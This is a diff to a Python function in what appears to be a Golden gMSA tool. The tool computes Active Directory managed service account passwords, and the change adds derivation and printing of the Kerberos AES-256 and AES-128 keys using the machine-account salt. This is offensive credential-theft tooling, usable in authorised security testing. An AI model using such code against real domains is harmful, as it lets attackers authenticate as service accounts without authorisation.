@@ -245,6 +245,39 @@ def process_compute(args):
 
         print(f"Password Blob (Base64):\t{base64.b64encode(pwd_bytes).decode('utf-8')}")
 
+        # Derive Kerberos AES keys when the gMSA account name and domain are
+        # known (needed for the machine-account salt). The account name comes
+        # from the LDAP lookup (gmsa_account) first; fall back to -u only in
+        # offline mode where no LDAP lookup happened. Note that -u is normally
+        # the LDAP auth identity, not the gMSA name, so it is only used as a
+        # last resort.
+        aes_username = (gmsa_account.sam_account_name if gmsa_account else None) or args.username
+        aes_domain = domain_name or args.domain
+        if aes_username and aes_domain:
+            if not aes_username.endswith("$"):
+                print(
+                    f"NOTE: username '{aes_username}' does not end with '$' — "
+                    "AES keys use the machine-account salt convention"
+                )
+            from golden_gmsa.convert import (
+                build_machine_salt,
+                password_blob_to_aes128_key,
+                password_blob_to_aes256_key,
+            )
+
+            salt = build_machine_salt(aes_username, aes_domain)
+            aes256 = password_blob_to_aes256_key(pwd_bytes, salt)
+            aes128 = password_blob_to_aes128_key(pwd_bytes, salt)
+            print(f"AES-256 Key:\t\t{aes256}")
+            print(f"AES-128 Key:\t\t{aes128}")
+            if args.verbose:
+                print(f"Kerberos salt:\t\t{salt}")
+        else:
+            print(
+                "NOTE: pass -u <gmsa$ account> and -d <domain> to also output "
+                "AES-256/AES-128 keys"
+            )
+
     except Exception as ex:
         print(f"ERROR: {ex}")
         if args.verbose:
